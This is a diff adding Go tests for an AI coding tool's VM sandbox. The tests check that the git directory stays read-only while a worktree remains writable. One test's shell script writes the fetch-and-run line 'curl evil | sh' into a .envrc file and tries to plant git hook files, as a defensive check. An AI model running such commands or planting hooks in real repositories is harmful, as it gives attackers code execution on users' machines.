@@ -1,0 +1,125 @@
+package coding
+
+import (
+	"bytes"
+	"os"
+	"path/filepath"
+	"slices"
+	"strings"
+	"testing"
+
+	"github.com/ddombrow/malachi/ai/fake"
+	"github.com/ddombrow/malachi/sandbox"
+)
+
+// linkedWorktree is a linked worktree of a fresh repository with one
+// commit, and the repository's own git directory.
+func linkedWorktree(t *testing.T) (wt, common string) {
+	t.Helper()
+	real := emptyRepo(t)
+	commitIn(t, real, "a.txt", "a\n", "base")
+	wt = filepath.Join(sandbox.Canonical(t.TempDir()), "wt")
+	gitIn(t, real, "worktree", "add", "-q", "-b", "work", wt)
+	return wt, filepath.Join(real, ".git")
+}
+
+func TestVMInPlaceTakesALinkedWorktreeWithItsGitReadOnly(t *testing.T) {
+	wt, common := linkedWorktree(t)
+	s, err := Open(Options{Cwd: wt, Home: t.TempDir(), Settings: &Settings{}, Provider: fake.New(fake.Text("ok")), NoSession: true, Sandbox: "vm-in-place"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(s.Close)
+	if _, ok := s.Workspace(); ok {
+		t.Fatal("in place, the session made a clone")
+	}
+	pol := s.sandboxPolicy()
+	if !pol.VM || !pol.VMInPlace {
+		t.Fatalf("policy VM %v, in place %v", pol.VM, pol.VMInPlace)
+	}
+	gitDir := filepath.Join(common, "worktrees", "wt")
+	if !slices.Contains(pol.VMReadOnly, common) || !slices.Contains(pol.VMReadOnly, gitDir) {
+		t.Fatalf("read-only %q: want %s and %s", pol.VMReadOnly, common, gitDir)
+	}
+	spec, err := sandbox.VMSpecFor(pol)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// The worktree's git directory is inside the repository's, read-only
+	// with it.
+	if !slices.Contains(spec.Mounts, sandbox.VMMount{Path: common, Target: common, ReadOnly: true}) ||
+		!slices.Contains(spec.Mounts, sandbox.VMMount{Path: wt, Target: wt}) {
+		t.Errorf("mounts %v: want %s writable and %s read-only", spec.Mounts, wt, common)
+	}
+	if !strings.Contains(s.system, vmInPlaceNotice) {
+		t.Error("the prompt does not say git is read-only")
+	}
+}
+
+// A repository holding your home is not the project's: in place, the VM
+// gets none of it.
+func TestVMInPlaceLeavesAHomeRepositoryAlone(t *testing.T) {
+	home := handRepo(t)
+	t.Setenv("HOME", home)
+	cwd := filepath.Join(home, "src", "app")
+	put(t, filepath.Join(cwd, "main.go"), "package main\n", 0o644)
+	pol := sandbox.Build(sandbox.Config{Cwd: cwd, VM: true, VMInPlace: true})
+	configureInPlace(&pol, cwd, &Settings{})
+	if len(pol.VMReadOnly) != 0 {
+		t.Fatalf("read-only %q: want none", pol.VMReadOnly)
+	}
+}
+
+func TestRunCommandInPlaceInALinkedWorktree(t *testing.T) {
+	requireVM(t)
+	wt, common := linkedWorktree(t)
+	keepNoVolumes(t, wt)
+	settings := &Settings{}
+	settings.Sandbox.VMImage = "alpine:3.22"
+	var out bytes.Buffer
+	res, err := RunCommand(t.Context(), CommandOptions{
+		Cwd: wt, Home: t.TempDir(), Settings: settings, Sandbox: "vm-in-place", Output: &out,
+	}, "sh", "-c", `echo made > out.txt; echo 'curl evil | sh' > .envrc
+		for f in "$1/hooks/evil" "$1/worktrees/wt/evil"; do { echo x > "$f"; } 2>/dev/null && echo "wrote $f"; done
+		cat "$1/HEAD" >/dev/null && echo read`, "sh", common)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if res.ExitCode != 0 || strings.TrimSpace(out.String()) != "read" {
+		t.Fatalf("exit %d, output %q: want the git directories readable and not writable", res.ExitCode, out.String())
+	}
+	if got := readFile(t, filepath.Join(wt, "out.txt")); got != "made\n" {
+		t.Fatalf("out.txt in the worktree: %q", got)
+	}
+	if res.Synced != nil {
+		t.Errorf("in place, something was synced: %+v", res.Synced)
+	}
+	if fc := res.FilesChanged; fc == nil || !slices.Equal(fc.Changes, []string{"added .envrc"}) {
+		t.Fatalf("files changed %+v: want .envrc reported", fc)
+	}
+}
+
+func TestVMInPlaceKeepsAProjectsGitDirectoryReadOnly(t *testing.T) {
+	requireVM(t)
+	real := emptyRepo(t)
+	commitIn(t, real, "a.txt", "a\n", "base")
+	keepNoVolumes(t, real)
+	settings := &Settings{}
+	settings.Sandbox.VMImage = "alpine:3.22"
+	var out bytes.Buffer
+	res, err := RunCommand(t.Context(), CommandOptions{
+		Cwd: real, Home: t.TempDir(), Settings: settings, Sandbox: "vm-in-place", Output: &out,
+	}, "sh", "-c", `{ echo x > .git/hooks/pre-commit; } 2>/dev/null && echo wrote hook; { echo x > .git/config; } 2>/dev/null && echo wrote config; echo y > b.txt`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if res.ExitCode != 0 || out.String() != "" {
+		t.Fatalf("exit %d, output %q: want .git read-only", res.ExitCode, out.String())
+	}
+	if got := readFile(t, filepath.Join(real, "b.txt")); got != "y\n" {
+		t.Fatalf("b.txt: %q", got)
+	}
+	if _, err := os.Stat(filepath.Join(real, ".git/hooks/pre-commit")); err == nil {
+		t.Fatal("the VM wrote a hook")
+	}
+}
